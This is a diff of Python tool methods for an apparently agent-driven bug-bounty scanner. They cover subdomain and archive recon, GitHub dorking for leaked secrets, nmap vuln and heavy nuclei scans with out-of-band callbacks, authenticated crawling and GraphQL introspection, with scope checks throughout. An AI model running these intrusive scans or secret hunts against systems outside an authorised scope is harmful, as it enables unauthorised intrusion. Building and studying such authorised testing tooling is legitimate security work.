+        wf = inp.get("workflow") if isinstance(inp.get("workflow"), dict) else None
+        if not wf and inp.get("pack"):                 # run a named reusable technique pack
+            import packs
+            p = packs.get(inp["pack"])
+            if not p:
+                return ToolResult("run_workflow", inp["pack"], False, "", [], f"unknown pack '{inp['pack']}'")
+            wf = dict(p); wf["inputs"] = inp.get("inputs") or {}
+        if not wf:
+            wf = inp
+        res = await _wf.run(self, wf)
+        return ToolResult("run_workflow", str(wf.get("id", "")), True, json.dumps(res)[:4000], [])
+
+    async def _list_workflows(self, inp: dict) -> ToolResult:
+        """PASSIVE: list the built-in reusable technique packs and the inputs each needs.
+        Run one with run_workflow{pack:"<id>", inputs:{...}} — general across targets."""
+        import packs
+        return ToolResult("list_workflows", "", True, json.dumps(packs.list_packs()), [])
+
+    async def _benchmark_lab(self, inp: dict) -> ToolResult:
+        """ACTIVE (lab-only, SEPARATE from detection): score coverage against a known lab's
+        completion oracle (juiceshop / dvwa). Auto-detects the lab from the page if not
+        given. For benchmark measurement — never hardcoded into scanners."""
+        import labs
+        base = (inp.get("base_url") or inp.get("url") or "").strip()
+        if not base or not self.scope.validate(base)[0]:
+            return ToolResult("benchmark_lab", base, False, "", [], "SCOPE BLOCK or missing base_url")
+        lab = inp.get("lab")
+        if not lab:
+            try:
+                import httpx
+                async with httpx.AsyncClient(verify=False, timeout=10, headers={"User-Agent": _UA}) as c:
+                    html = (await c.get(base)).text
+                lab = labs.detect(html)
+            except Exception:
+                lab = None
+        if not lab:
+            return ToolResult("benchmark_lab", base, True,
+                              json.dumps({"note": "no known lab detected", "available": labs.list_labs()}), [])
+        return ToolResult("benchmark_lab", base, True, json.dumps(labs.benchmark(lab, base)), [])
+
+    def _graph_add_url(self, u: str) -> None:
+        """Grow the LIVE canonical graph as URLs are discovered: host -> endpoint (-> object) nodes
+        with provenance. Best-effort; never raises. This is what makes the graph a live world model."""
+        try:
+            import authz_matrix as _am
+            p = urlparse(u)
+            host, path = p.netloc, (p.path or "/")
+            eid = self.graph.observe("endpoint", (host + path) if host else path, label=path,
+                                     source="live-recon")
+            if host:
+                hid = self.graph.observe("host", host, source="live-recon")
+                self.graph.link(hid, eid, "serves", source="live-recon")
+            if _am.is_object_path(path):
+                oid = self.graph.observe("object", (host + path) if host else path, label=path,
+                                         source="live-recon", enables=["foreign_object_read"])
+                self.graph.link(eid, oid, "exposes", source="live-recon")
+        except Exception:
+            pass
+
+    def _add_urls(self, urls) -> None:
+        for u in urls:
+            if not u or u in self.urls:
+                continue
+            # never let a session-destroying endpoint into the surface (self-logout)
+            p = urlparse(u)
+            if _SESSION_KILL_RE.search((p.path or "") + ("?" + p.query if p.query else "")):
+                continue
+            if _RECURSIVE_LEAK_RE.search(p.path or ""):        # recursive _debug/_debug junk
+                continue
+            if surface_mod.clean_url(u) and self.scope.validate(u)[0]:
+                self.urls.append(u)
+                self._graph_add_url(u)     # grow the live world model as the surface is discovered
+
+    async def _http(self, url: str, method: str = "GET", headers: dict = None,
+                    body: str = None, capture: bool = True, finding_id: str = None):
+        """Send one request via httpx; optionally capture a redacted exchange."""
+        import httpx
+        req_headers = {"User-Agent": _UA, **(self.session_headers or {}), **(headers or {})}
+        try:
+            async with httpx.AsyncClient(verify=False, follow_redirects=True, timeout=15) as c:
+                r = await c.request(method.upper(), url, headers=req_headers,
+                                    content=(body.encode() if body else None))
+                try:
+                    text = r.text
+                except Exception:
+                    text = ""
+                resp = {"status": r.status_code, "headers": dict(r.headers), "body": text,
+                        "length": len(r.content), "final_url": str(r.url)}
+                self._harvest_body(resp["final_url"] or url, resp["headers"], text)
+                try:
+                    self.capture.add(method, url, resp["status"], req_headers=req_headers,
+                                     resp_headers=resp["headers"], resp_len=resp["length"], engine="http",
+                                     resp_ct=resp["headers"].get("content-type", ""))
+                except Exception:
+                    pass
+        except Exception as e:
+            return {"error": str(e), "status": 0, "headers": {}, "body": "", "length": 0, "final_url": url}
+
+        if capture and self.mission_id:
+            db.add_exchange(self.mission_id, {
+                "url": url, "method": method.upper(), "request_headers": req_headers,
+                "request_body": body, "status_code": resp["status"],
+                "response_headers": resp["headers"], "response_body": text[:4000]},
+                finding_id=finding_id)
+        return resp
+
+    def _attach_poc(self, f: dict, req_url: str, resp=None, method: str = "GET",
+                    body: str = None, timing: str = None) -> dict:
+        """Attach the EXACT confirming request/response to a finding so its PoC shows the
+        real injecting request, not a reconstruction. The native probes use private HTTP
+        clients (for raw-request control), so without this their proving exchange is lost.
+        `resp` may be an httpx.Response, a dict (status/body), or None. Rendered by the
+        report's raw-proof blocks (request/response/timing) + the /poc export."""
+        req = f"{method.upper()} {req_url}"
+        if body:
+            req += f"\n\n{body}"
+        f["request"] = req
+        curl = "curl -i -sk " + ("-X " + method.upper() + " " if method.upper() != "GET" else "") + f"'{req_url}'"
+        if body:
+            curl += f" --data '{body}'"
+        if self.session_headers:
+            curl += "   # add your authorized session (Cookie/Authorization) to reproduce"
+        f["curl"] = curl
+        if resp is not None:
+            status = getattr(resp, "status_code", None)
+            text = getattr(resp, "text", None)
+            if status is None and isinstance(resp, dict):
+                status, text = resp.get("status"), resp.get("body")
+            if status is not None:
+                f["response"] = f"HTTP {status}\n" + str(text or "")[:1500]
+        if timing:
+            f["timing"] = timing
+        return f
+
+    def _ni(self, std: int, deep: int, insane: int) -> int:
+        """Intensity-scaled cap: the native probes widen their parameter/payload breadth
+        as intensity rises (standard keeps today's fast bounds; deep/insane dig wider)."""
+        return {"standard": std, "deep": deep, "insane": insane}.get(
+            getattr(self, "intensity", "standard"), std)
+
+    # ── PASSIVE ──────────────────────────────────────────────────
+    async def _run_subfinder(self, inp: dict) -> ToolResult:
+        domain = inp["domain"]
+        # deep/insane: query ALL sources (-all) for a wider subdomain surface (slower).
+        allsrc = ["-all"] if getattr(self, "intensity", "standard") in ("deep", "insane") else []
+        out, err = await self._cmd(["subfinder", "-d", domain, "-silent", "-json"] + allsrc,
+                                   timeout=240 if allsrc else 120)
+        if err.startswith("__MISSING__"):
+            return ToolResult("subfinder", domain, False, "", [], "subfinder not installed")
+        subs = []
+        for line in out.strip().split("\n"):
+            if not line.strip():
+                continue
+            try:
+                sub = json.loads(line).get("host", "")
+            except Exception:
+                sub = line.strip()
+            if sub and self.scope.validate(sub)[0]:
+                subs.append({"subdomain": sub})
+        self.recon["subdomains"].extend(s["subdomain"] for s in subs)
+        return ToolResult("subfinder", domain, True, f"{len(subs)} subdomains found", subs)
+
+    async def _get_json(self, url: str, timeout: int = 30):
+        """GET a URL and parse JSON regardless of content-type (crt.sh / archive.org)."""
+        import httpx
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, timeout=timeout,
+                                     headers={"User-Agent": _UA}) as c:
+            r = await c.get(url)
+            if r.status_code != 200:
+                return None
+            return json.loads(r.text)
+
+    async def _run_crtsh(self, inp: dict) -> ToolResult:
+        domain = inp["domain"]
+        subs = []
+        try:
+            data = await self._get_json(f"https://crt.sh/?q=%.{domain}&output=json", timeout=30) or []
+            seen = set()
+            for entry in data:
+                for name in entry.get("name_value", "").split("\n"):
+                    name = name.strip().lstrip("*.")
+                    if name and name not in seen and self.scope.validate(name)[0]:
+                        seen.add(name)
+                        subs.append({"subdomain": name, "source": "crt.sh"})
+        except Exception as e:
+            return ToolResult("crtsh", domain, False, "", [], str(e))
+        self.recon["subdomains"].extend(s["subdomain"] for s in subs)
+        return ToolResult("crtsh", domain, True, f"{len(subs)} CT log entries", subs)
+
+    async def _run_wayback(self, inp: dict) -> ToolResult:
+        domain = inp["domain"].lstrip("*.")
+        urls = []
+        try:
+            api = (f"https://web.archive.org/cdx/search/cdx?url={domain}/*"
+                   "&output=json&fl=original&collapse=urlkey&limit=1500")
+            rows = await self._get_json(api, timeout=40) or []
+            for row in rows[1:]:  # skip header row
+                u = row[0] if isinstance(row, list) else row
+                if u and self.scope.validate(u)[0]:
+                    urls.append(u)
+        except Exception as e:
+            return ToolResult("wayback", domain, False, "", [], str(e))
+        urls = list(dict.fromkeys(urls))
+        self._add_urls(urls)
+        # Provenance: archived endpoints enter the canonical graph tagged (source=wayback,
+        # archived=True, tested=False, LOW conf) so they carry WHERE-they-came-from and land on
+        # the needs-validation queue — an archived path is a hint to check against the CURRENT
+        # target, never a live finding. Mirrors what github_recon already does for repo facts.
+        try:
+            if getattr(self, "graph", None) is not None:
+                import archive_intel as _ai
+                _ai.ingest_archived_endpoints(self.graph, domain, urls, source="wayback")
+        except Exception:
+            pass
+        return ToolResult("wayback", domain, True, f"{len(urls)} archived URLs", [{"url": u} for u in urls[:50]])
+
+    async def _run_dns(self, inp: dict) -> ToolResult:
+        domain = inp["domain"].lstrip("*.")
+        try:
+            frag = await dns_recon.gather_dns(domain)
+        except Exception as e:
+            return ToolResult("dns", domain, False, "", [], str(e))
+        self.recon["email"] = frag["email"]
+        self.recon["caa_records"] = frag["caa_records"]
+        self.recon["vendors"] = frag.get("vendors", [])
+        self.recon["dns"] = frag["dns"]
+        em = frag["email"]
+        out = (f"SPF {'set' if em['spf'] else 'MISSING'}, "
+               f"DMARC {'set' if em['dmarc'] else 'MISSING'}, "
+               f"{len(frag['caa_records'])} CAA, {len(frag['vendors'])} vendors")
+        return ToolResult("dns", domain, True, out, [{
+            "spf": em["spf"], "dmarc": em["dmarc"], "caa": frag["caa_records"],
+            "vendors": frag["vendors"], "mx": frag["dns"]["mx"], "ns": frag["dns"]["ns"]}])
+
+    async def _run_asn(self, inp: dict) -> ToolResult:
+        domain = inp["domain"].lstrip("*.")
+        try:
+            intel = await dns_recon.ip_intel(domain)
+        except Exception as e:
+            return ToolResult("asn", domain, False, "", [], str(e))
+        asn = intel.get("asn") or {}
+        self.recon.setdefault("ip_intel", []).append(intel)
+        out = f"{len(intel.get('ips', []))} IP(s)"
+        if asn.get("asn"):
+            out += f", AS{asn['asn'].split()[0] if asn.get('asn') else ''} {asn.get('as_name', '')} " \
+                   f"range {asn.get('prefix', '')}"
+        return ToolResult("asn", domain, True, out.strip(), [{
+            "ips": intel.get("ips", []), "asn": asn.get("asn", ""), "as_name": asn.get("as_name", ""),
+            "prefix": asn.get("prefix", ""), "country": asn.get("country", ""),
+            "registry": asn.get("registry", "")}])
+
+    async def _run_github_recon(self, inp: dict) -> ToolResult:
+        import httpx
+        import github_recon as ghr
+        domain = inp["domain"].lstrip("*.")
+        token = os.getenv("BBH_GITHUB_TOKEN") or os.getenv("GITHUB_TOKEN")
+        if not token:
+            return ToolResult("github_recon", domain, True,
+                              "Skipped — set BBH_GITHUB_TOKEN (your own read-only GitHub PAT) to enable", [])
+        base = os.getenv("BBH_GITHUB_API", "https://api.github.com").rstrip("/")
+        delay = float(os.getenv("BBH_GITHUB_DELAY", "2"))   # respect ~30/min code search
+        dorks = ghr.build_dorks(domain, inp.get("org", ""), inp.get("extra_terms"))[:14]
+        headers = {"User-Agent": _UA, "Authorization": f"Bearer {token}",
+                   "Accept": "application/vnd.github.text-match+json"}
+        findings, seen, hits_total, rate_limited = [], set(), 0, False
+        async with httpx.AsyncClient(timeout=20, headers=headers) as c:
+            for i, q in enumerate(dorks):
+                try:
+                    r = await c.get(f"{base}/search/code", params={"q": q, "per_page": 10})
+                except Exception:
+                    continue
+                if r.status_code in (403, 429):             # rate limited — stop politely
+                    rate_limited = True
+                    break
+                if r.status_code != 200:
+                    continue
+                try:
+                    items = ghr.parse_code_search(r.json())
+                except Exception:
+                    items = []
+                hits_total += len(items)
+                for it in items:
+                    key = (it["repo"], it["path"])
+                    if key in seen:
+                        continue
+                    seen.add(key)
+                    f = ghr.classify_hit(it, domain, q)
+                    if f:
+                        findings.append(f)
+                if i < len(dorks) - 1 and delay > 0:
+                    await asyncio.sleep(delay)
+        self.recon.setdefault("github", []).append(
+            {"domain": domain, "dorks": len(dorks), "hits": hits_total, "findings": len(findings)})
+        # provenance: repo secret-leaks -> canonical-graph credential nodes (hash fingerprint + flagged
+        # for bounded validation; the raw secret is NEVER stored). Makes archive_intel part of recon.
+        try:
+            import archive_intel as _ai
+            secrets = [{"kind": "secret", "value": f.get("evidence", ""), "ref": None}
+                       for f in findings if "secret-leak" in (f.get("tags") or [])]
+            if secrets:
+                _ai.ingest_repo_findings(self.graph, domain, secrets, source="github")
+        except Exception:
+            pass
+        note = " (rate-limited, partial)" if rate_limited else ""
+        return ToolResult("github_recon", domain, True,
+                          f"{len(dorks)} dorks, {hits_total} hits, {len(findings)} secret/lead finding(s){note}",
+                          findings)
+
+    # ── ACTIVE ───────────────────────────────────────────────────
+    async def _run_httpx(self, inp: dict) -> ToolResult:
+        targets = inp["targets"]
+        # host -> explicit base URL (scheme+port) for non-standard targets. When a
+        # target has one, probe that exact URL so a local app on e.g. :42000 is found.
+        bases = inp.get("bases") or {}
+        ports = inp.get("ports", "80,443,8080,8443,3000,8000,9000")
+        tmp = None
+        try:
+            with tempfile.NamedTemporaryFile(mode="w", suffix=".txt", delete=False) as f:
+                for t in targets[:400]:
+                    f.write((bases.get(t) or t) + "\n")
+                tmp = f.name
+            out, err = await self._cmd(
+                ["httpx", "-l", tmp, "-ports", ports, "-status-code", "-title",
+                 "-tech-detect", "-silent", "-json"], timeout=300)
+        finally:
+            if tmp and os.path.exists(tmp):
+                os.unlink(tmp)
+        hosts = []
+        missing = err.startswith("__MISSING__")
+        if not missing:
+            for line in out.strip().split("\n"):
+                if not line.strip():
+                    continue
+                try:
+                    d = json.loads(line)
+                    h = {"url": d.get("url"), "status": d.get("status-code"), "title": d.get("title"),
+                         "tech": d.get("technologies", []), "webserver": d.get("webserver")}
+                    hosts.append(h)
+                except Exception:
+                    pass
+        # Fallback probe: if the binary is absent OR returned nothing, a plain
+        # HTTP(S) request still tells us which targets are live — so run_httpx
+        # never reports "0 live" for a host that http_probe can reach.
+        note = ""
+        if not hosts:
+            hosts = await self._httpx_fallback(targets, bases)
+            if missing and hosts:
+                note = " (via direct probe; httpx binary absent)"
+        self.recon["live_hosts"].extend(hosts)
+        self._add_urls([h["url"] for h in hosts if h.get("url")])
+        if not hosts and missing:
+            return ToolResult("httpx", "", False, "", [], "httpx not installed and no target answered a direct probe")
+        return ToolResult("httpx", f"{len(targets)} probed", True, f"{len(hosts)} live hosts{note}", hosts)
+
+    async def _httpx_fallback(self, targets: list, bases: dict = None) -> list:
+        """Detect liveness with a direct GET when the httpx binary is missing or
+        found nothing. Bounded, scheme-normalised, scope already validated."""
+        bases = bases or {}
+        hosts = []
+        for t in targets[:25]:
+            base = bases.get(t) or (t if "://" in t else None)
+            candidates = [base] if base else [f"https://{t}", f"http://{t}"]
+            for url in candidates:
+                r = await self._http(url, "GET", capture=False)
+                if not r.get("error") and r.get("status"):
+                    title = ""
+                    m = re.search(r"<title[^>]*>(.*?)</title>", r.get("body", ""), re.I | re.S)
+                    if m:
+                        title = m.group(1).strip()[:120]
+                    hosts.append({"url": r.get("final_url") or url, "status": r["status"],
+                                  "title": title, "tech": [],
+                                  "webserver": {k.lower(): v for k, v in r["headers"].items()}.get("server")})
+                    break   # first scheme that answers wins
+        return hosts
+
+    async def _http_probe(self, inp: dict) -> ToolResult:
+        url = inp["url"]
+        r = await self._http(url, "GET")
+        if r.get("error"):
+            return ToolResult("http_probe", url, False, "", [], r["error"])
+        headers = {k.lower(): v for k, v in r["headers"].items()}
+        title = ""
+        m = re.search(r"<title[^>]*>(.*?)</title>", r["body"], re.I | re.S)
+        if m:
+            title = m.group(1).strip()[:120]
+        # extract in-scope links + params to seed surface
+        links = re.findall(r"""(?:href|src|action)=["']([^"'#]+)""", r["body"], re.I)
+        abs_links = []
+        base = urlparse(r["final_url"] or url)
+        for l in links:
+            if l.startswith("http"):
+                abs_links.append(l)
+            elif l.startswith("/"):
+                abs_links.append(f"{base.scheme}://{base.netloc}{l}")
+        self._add_urls([url] + abs_links)
+        # Forms feed the injection surface. POST forms are stored so the planner can
+        # reach POST-body sinks (e.g. the XML stock-check form → run_xxe). GET forms are
+        # turned into a parameterized URL with benign values so query-injection probes
+        # (run_sqli/run_sqlmap/run_xss/…) actually reach their inputs — otherwise a
+        # GET-form SQLi like DVWA's ?id= is never tested (it's not a plain href).
+        try:
+            import csrf_tool as _csrf
+            forms = self.recon.setdefault("forms", [])
+            seen_actions = {f.get("action") for f in forms}
+            synth_urls = []
+            for fm in _csrf.parse_forms(r["body"], r["final_url"] or url):
+                act = fm.get("action")
+                method = (fm.get("method") or "GET").upper()
+                if not act or not self.scope.validate(act)[0]:
+                    continue
+                if method == "POST":
+                    if act not in seen_actions:
+                        forms.append({"action": act, "method": "POST", "fields": fm.get("inputs", [])})
+                        seen_actions.add(act)
+                else:
+                    names = [n for n in (fm.get("inputs") or []) if n]
+                    if names:
+                        base_act = act.split("#")[0]
+                        sep = "&" if "?" in base_act else "?"
+                        qs = "&".join(f"{_n}=1" for _n in names[:12])
+                        synth = f"{base_act}{sep}{qs}"
+                        if self.scope.validate(synth)[0]:
+                            synth_urls.append(synth)
+            if synth_urls:
+                self._add_urls(synth_urls)     # enter the surface as parameterized endpoints
+        except Exception:
+            pass
+        # feed guidance's http-header rules (first probe wins as the app root)
+        if not self.recon.get("http"):
+            self.recon["http"] = {"ok": True, "headers": r["headers"],
+                                  "final_url": r["final_url"], "is_https": url.startswith("https")}
+        lh = {"url": r["final_url"] or url, "status": r["status"], "title": title,
+              "tech": [], "webserver": headers.get("server")}
+        if not any(h.get("url") == lh["url"] for h in self.recon["live_hosts"]):
+            self.recon["live_hosts"].append(lh)
+        sec = {h: (h in headers) for h in
+               ("content-security-policy", "strict-transport-security", "x-frame-options")}
+        out = {"status": r["status"], "title": title, "server": headers.get("server"),
+               "security_headers": sec, "links_found": len(abs_links)}
+        return ToolResult("http_probe", url, True, f"{r['status']} {title}"[:80], [out])
+
+    async def _run_whatweb(self, inp: dict) -> ToolResult:
+        target = inp["target"]
+        out, err = await self._cmd(["whatweb", "--log-json=/dev/stdout", "-q", target], timeout=60)
+        if err.startswith("__MISSING__"):
+            return ToolResult("whatweb", target, False, "", [], "whatweb not installed")
+        findings = []
+        for line in out.strip().split("\n"):
+            if not line.strip():
+                continue
+            try:
+                findings.append(json.loads(line))
+            except Exception:
+                pass
+        return ToolResult("whatweb", target, True, "Fingerprint complete", findings)
+
+    async def _run_fingerprint(self, inp: dict) -> ToolResult:
+        import fingerprint as fp
+        url = inp["url"]
+        r = await self._http(url, "GET", capture=True)
+        if r.get("error"):
+            return ToolResult("fingerprint", url, False, "", [], r["error"])
+        set_cookie = ""
+        for k, v in (r.get("headers") or {}).items():
+            if k.lower() == "set-cookie":
+                set_cookie = v
+                break
+        techs = fp.fingerprint(r.get("headers", {}), set_cookie, r.get("body", ""))
+        # merge tech names into recon live_hosts for the guidance engine
+        names = [t["name"] for t in techs]
+        final = r.get("final_url") or url
+        for lh in self.recon["live_hosts"]:
+            if lh.get("url") == final:
+                lh["tech"] = list(dict.fromkeys((lh.get("tech") or []) + names))
+                break
+        else:
+            self.recon["live_hosts"].append({"url": final, "status": r.get("status"),
+                                              "title": "", "tech": names, "webserver": None})
+        findings = []
+        for t in fp.version_disclosures(techs):
+            findings.append({
+                "title": f"Version disclosure: {t['name']} {t['version']}", "severity": "low", "target": final,
+                "description": f"{t['name']} version {t['version']} is disclosed via {t['source']}.",
+                "impact": "A precise version lets an attacker match known CVEs for that build.",
+                "reproduction_steps": [f"Read the {t['source']} on {final}",
+                                       f"Search the CVE database for {t['name']} {t['version']}"],
+                "cwe": "CWE-200", "family": "fingerprint", "tags": ["fingerprint", "disclosure"],
+                "confidence": "candidate"})
+        summary = ", ".join(f"{t['name']}{(' ' + t['version']) if t['version'] else ''}" for t in techs[:8]) or "none"
+        return ToolResult("fingerprint", url, True, f"stack: {summary}",
+                          findings + [{"technologies": techs}])
+
+    async def _run_nmap(self, inp: dict) -> ToolResult:
+        target = inp["target"]
+        flags = inp.get("flags", "-sT -sV --top-ports 1000 -T3")
+        from security import safe_flags
+        flag_tokens = safe_flags(flags, ("-s", "-p", "-T", "--top-ports", "-Pn", "-n", "--open"))
+        out, err = await self._cmd(["nmap"] + flag_tokens + ["-oX", "-", target], timeout=360)
+        if err.startswith("__MISSING__"):
+            return ToolResult("nmap", target, False, "", [], "nmap not installed")
+        ports = []
+        try:
+            root = ET.fromstring(out)
+            for port in root.findall(".//port"):
+                state = port.find("state")
+                if state is not None and state.get("state") == "open":
+                    svc = port.find("service")
+                    pid = port.get("portid")
+                    proto = port.get("protocol")
+                    name = svc.get("name", "") if svc is not None else ""
+                    ver = f"{svc.get('product', '')} {svc.get('version', '')}".strip() if svc is not None else ""
+                    ports.append({"port": pid, "proto": proto, "service": name, "version": ver})
+                    self.recon["nmap"]["open_ports"].append(f"{pid}/{proto} open {name} {ver}".strip())
+        except Exception:
+            pass
+        return ToolResult("nmap", target, True, f"{len(ports)} open ports", ports)
+
+    async def _run_nmap_vuln(self, inp: dict) -> ToolResult:
+        """Heavyweight nmap NSE vulnerability scan — the full `vuln` script category
+        minus DoS (never crash the target), with service/version detection to drive
+        the scripts. The script selection is HARD-CODED (not taken from free-form
+        flags) so `--script` can never be operator-injected. Results are version/
+        behaviour-based network-vuln signals, so every hit is a truth-first advisory
+        LEAD (candidate confidence), never a confirmed finding. INTRUSIVE + slow."""
+        import nmap_nse
+        target = inp["target"]
+        if not self.scope.validate(target)[0]:
+            return ToolResult("nmap_vuln", target, False, "", [], f"SCOPE BLOCK: {target} not in scope")
+        # `vuln and not dos` = every vulnerability-category script except denial-of-
+        # service ones; --script-timeout caps any single slow script.
+        cmd = ["nmap", "-sV", "--script", "vuln and not dos", "--script-timeout", "120s",
+               "-oX", "-", target]
+        out, err = await self._cmd(cmd, timeout=int(inp.get("timeout", 900)))
+        if err.startswith("__MISSING__"):
+            return ToolResult("nmap_vuln", target, False, "", [], "nmap not installed")
+        findings = nmap_nse.parse_nse_vuln(out, target)
+        self.recon.setdefault("nmap_vuln", []).extend(findings)
+        return ToolResult("nmap_vuln", target, True,
+                          f"{len(findings)} NSE vuln lead(s) [heavyweight vuln category, DoS excluded]",
+                          findings)
+
+    async def _run_nuclei(self, inp: dict) -> ToolResult:
+        target = inp["target"]
+        # HEAVY mode = the full vulnerability template set (CVEs, network vulns,
+        # misconfig, exposures, default creds, weak SSL, takeovers). Much broader and
+        # slower than the default safe tags. Because heavy templates include
+        # version/behaviour-based CVE matches that are not exploit-confirmed, heavy
+        # results are TRUTH-FIRST advisory LEADS (candidate confidence) — the default
+        # safe-tag run stays confirmed (its misconfig/exposure matches are reliable).
+        # deep/insane intensity auto-promotes nuclei to the full template set (as leads),
+        # so "maximum coverage" needs no separate toggle — the explicit heavy flag still works.
+        heavy = bool(inp.get("heavy")) or getattr(self, "intensity", "standard") in ("deep", "insane")
+        default_tags = ("cve,network,misconfiguration,exposure,default-login,exposed-panels,ssl,takeover"
+                        if heavy else "tech,misconfig,exposed-panels")
+        tags = inp.get("tags", default_tags)
+        severity = inp.get("severity", "low,medium,high,critical")
+        # insane throws more concurrency at it; heavy runs get a longer budget.
+        conc = "50" if getattr(self, "intensity", "standard") == "insane" else "25"
+        timeout = int(inp.get("timeout", 900 if heavy else 360))
+        # OOB/interactsh: standard keeps it OFF (faster, no external dependency), but
+        # deep/insane turn it ON so nuclei's BLIND templates (blind SSRF/RCE, log4j,
+        # SSTI callbacks) can actually confirm out-of-band. A self-hosted interactsh
+        # server (INTERACTSH_SERVER) is used when set; otherwise nuclei's default.
+        oob = getattr(self, "intensity", "standard") in ("deep", "insane")
+        ncmd = ["nuclei", "-u", target, "-tags", tags, "-severity", severity,
+                "-c", conc, "-silent", "-json"]
+        if not oob:
+            ncmd.append("-no-interactsh")
+        else:
+            _iserver = os.getenv("INTERACTSH_SERVER", "").strip()
+            if _iserver:
+                ncmd += ["-iserver", _iserver]
+        out, err = await self._cmd(ncmd, timeout=timeout)
+        if err.startswith("__MISSING__"):
+            return ToolResult("nuclei", target, False, "", [], "nuclei not installed")
+        findings = []
+        for line in out.strip().split("\n"):
+            if not line.strip():
+                continue
+            try:
+                d = json.loads(line)
+                rec = {"template": d.get("template-id"), "name": d.get("info", {}).get("name"),
+                       "severity": d.get("info", {}).get("severity"), "url": d.get("matched-at"),
+                       "host": d.get("host"),
+                       "description": d.get("info", {}).get("description"),
+                       "cvss": d.get("info", {}).get("classification", {}).get("cvss-score"),
+                       "info": d.get("info", {}), "matched-at": d.get("matched-at")}
+                if heavy:
+                    rec["confidence"] = "candidate"   # heavy templates -> truth-first leads
+                    rec["family"] = "nuclei_heavy"
+                findings.append(rec)
+                self.recon["nuclei"].append(rec)
+            except Exception:
+                pass
+        label = ("heavy: full vuln template set -> leads" if heavy else "safe tags") + (" +OOB" if oob else "")
+        return ToolResult("nuclei", target, True, f"{len(findings)} findings [{label}]", findings)
+
+    async def _fetch_openapi(self, inp: dict) -> ToolResult:
+        url = inp["url"]
+        r = await self._http(url, "GET")
+        if r.get("error"):
+            return ToolResult("fetch_openapi", url, False, "", [], r["error"])
+        try:
+            spec = json.loads(r["body"])
+        except Exception:
+            return ToolResult("fetch_openapi", url, False, "", [], "Response is not valid JSON (not an OpenAPI spec)")
+        base = urlparse(r["final_url"] or url)
+        base_url = f"{base.scheme}://{base.netloc}"
+        endpoints = surface_mod.endpoints_from_openapi(spec, base_url)
+        endpoints = [e for e in endpoints if self.scope.validate(e)[0]]
+        self._add_urls(endpoints)
+        return ToolResult("fetch_openapi", url, True, f"{len(endpoints)} endpoints imported",
+                          [{"url": e} for e in endpoints[:50]])
+
+    async def _run_katana(self, inp: dict) -> ToolResult:
+        url = inp["url"]
+        _MISSING = "katana not installed (use http_probe / run_wayback instead)"
+        # Pass the operator's auth headers (e.g. a session Cookie) so the crawl reaches
+        # the POST-LOGIN surface. NOTE: katana's headless browser does NOT reliably
+        # carry custom headers, but the plain HTTP crawler DOES — so for an
+        # authenticated scan we crawl non-headless with -H; for an anonymous scan we
+        # use headless + form-fill so JS SPAs render and fire their XHRs.
+        auth_h = []
+        for k, v in (self.session_headers or {}).items():
+            if str(v).strip():
+                auth_h += ["-H", f"{k}: {v}"]
+        # never crawl a logout/session-kill URL — on an authed scan it would end the session
+        no_logout = ["-cos", "logout|log-?out|signout|sign-?out|logoff|deauth"]
+        # Intensity scales the crawl: deeper (-d), and at deep/insane also extract
+        # endpoints from JS with jsluice (-jsl) and pull known files (-kf all:
+        # robots.txt/sitemap.xml). More depth = a wider surface for every downstream
+        # probe. Timeouts grow so deep crawls finish. Pure discovery — truth-first neutral.
+        intensity = getattr(self, "intensity", "standard")
+        depth = {"standard": 2, "deep": 3, "insane": 5}.get(intensity, 2)
+        deep_flags = (["-jsl", "-kf", "all"] if intensity in ("deep", "insane") else [])
+        t_base = {"standard": 200, "deep": 420, "insane": 720}.get(intensity, 200)
+        crawl = ["-silent", "-jc", "-d", str(depth)] + deep_flags
+        if auth_h:
+            cmd = ["katana", "-u", url] + crawl + no_logout + auth_h  # authenticated crawl
+            out, err = await self._cmd(cmd, timeout=t_base)
+        else:
+            out, err = await self._cmd(
+                ["katana", "-u", url] + crawl + ["-headless", "-no-sandbox", "-aff"] + no_logout,
+                timeout=t_base + 40)
+        if err.startswith("__MISSING__"):
+            return ToolResult("katana", url, False, "", [], _MISSING)
+        # Nothing crawled (no headless browser, or an empty pass): retry a plain crawl
+        # (carrying auth headers if we have them) so we still capture the surface.
+        if not out.strip():
+            out, err = await self._cmd(["katana", "-u", url] + crawl + no_logout + auth_h, timeout=max(120, t_base - 20))
+            if err.startswith("__MISSING__"):
+                return ToolResult("katana", url, False, "", [], _MISSING)
+        urls = [u.strip() for u in out.splitlines() if u.strip().startswith("http")]
+        urls = [u for u in urls if self.scope.validate(u)[0]]
+        self._add_urls(urls)
+        try:                                    # crawled URLs are intel: routes + external urls
+            for _u in urls:
+                self.intel.add("url", _u, "katana")
+                _p = urlparse(_u).path
+                if _p and _p != "/":
+                    self.intel.add("route", _p, "katana")
+        except Exception:
+            pass
+        note = " (authenticated)" if auth_h else ""
+        if intensity != "standard":
+            note += f" [{intensity}: depth {depth}]"
+        return ToolResult("katana", url, True, f"{len(urls)} crawled URLs{note}", [{"url": u} for u in urls[:50]])
+
+    async def _gql_post(self, c, endpoint: str, payload):
+        """POST a GraphQL query/batch; return parsed JSON or None."""
+        try:
+            r = await c.post(endpoint, json=payload)
+            return r.json()
+        except Exception:
+            return None
+
+    async def _run_graphql(self, inp: dict) -> ToolResult:
+        import httpx
+        import graphql_tool as gql
+        url = inp["url"]
+        headers = {"User-Agent": _UA, "Content-Type": "application/json", **(self.session_headers or {})}
+        endpoint = None
+        introspection = None
+        async with httpx.AsyncClient(verify=False, follow_redirects=True, timeout=15, headers=headers) as c:
+            # discover the live GraphQL endpoint among common paths (in-scope only)
+            for cand in gql.endpoint_candidates(url):
+                if not self.scope.validate(cand)[0]:
+                    continue
+                resp = await self._gql_post(c, cand, {"query": "{__typename}"})
+                if gql.looks_like_graphql(resp):
+                    endpoint = cand
+                    break
+            if not endpoint:
+                return ToolResult("graphql", url, True, "No GraphQL endpoint found", [])
+
+            introspection = await self._gql_post(c, endpoint, {"query": gql.INTROSPECTION_QUERY})
+            batch_n = 5
+            batch_resp = await self._gql_post(c, endpoint, gql.build_batch_array("{__typename}", batch_n))
+            bogus_resp = await self._gql_post(c, endpoint, {"query": gql.BOGUS_FIELD_QUERY})
+
+        findings = gql.analyze(endpoint, introspection, batch_resp, batch_n, bogus_resp)
+        schema = gql.parse_schema(introspection)
+        # seed the surface with the endpoint + enumerated operations
+        self._add_urls([endpoint])
+        self.recon.setdefault("graphql", []).append({"endpoint": endpoint, **schema})
+        if self.mission_id:
+            await self._http(endpoint, "POST", {"Content-Type": "application/json"},
+                             body=json.dumps({"query": "{__typename}"}), capture=True)
